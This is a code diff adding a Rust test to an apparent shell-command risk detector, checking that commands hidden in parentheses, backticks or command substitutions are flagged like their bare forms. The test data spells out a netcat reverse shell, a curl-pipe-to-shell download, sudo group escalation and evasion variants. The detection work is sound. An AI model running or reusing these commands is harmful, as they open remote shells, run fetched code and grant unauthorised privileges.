@@ -219,3 +219,29 @@ fn reverse_shells_that_0_40_62_found_and_more_ways_to_give_code_are_critical() {
         assert!(!reasons(cmd).iter().any(|r| r.contains("reverse shell")), "{cmd}: {:?}", reasons(cmd));
     }
 }
+
+#[test]
+fn a_command_in_parentheses_or_a_substitution_is_judged_as_written_out() {
+    // each gives nothing in 0.40.64, the same command without the parentheses a finding
+    for (cmd, bare) in [
+        ("(nc -e /bin/sh 1.2.3.4 443) &", "nc -e /bin/sh 1.2.3.4 443"),
+        ("(python3 -c 'import socket')", "python3 -c 'import socket'"),
+        ("$(python3 -c 'import socket')", "python3 -c 'import socket'"),
+        ("x=$(python3 -c 'import socket')", "python3 -c 'import socket'"),
+        ("`usermod -aG sudo anna`", "usermod -aG sudo anna"),
+        ("(usermod -aG sudo anna)", "usermod -aG sudo anna"),
+        ("true;(python3 -c 'import socket')&", "python3 -c 'import socket'"),
+        ("echo \"$(python3 -c 'import socket')\"", "python3 -c 'import socket'"),
+        ("echo \"`usermod -aG sudo anna`\"", "usermod -aG sudo anna"),
+        ("!python3 -c 'import socket'", "python3 -c 'import socket'"),
+        ("py\\thon3 -c 'import socket'", "python3 -c 'import socket'"),
+        ("( curl -s http://x/a | sh )", "curl -s http://x/a | sh"),
+    ] {
+        assert!(worst(bare).is_some(), "{bare}");
+        assert_eq!(worst(cmd), worst(bare), "{cmd}: {:?}", reasons(cmd));
+    }
+    // a parenthesis inside quoted code does not cut the code, and one in double quotes is text
+    assert_eq!(worst("perl -e 'use Socket;connect(S,1)'"), Some(Severity::Critical));
+    assert_eq!(worst("perl -e \"use Socket;connect(S,1)\""), Some(Severity::Critical));
+    assert_eq!(worst("echo '(usermod -aG sudo anna)'"), worst("echo 'usermod -aG sudo anna'"));
+}
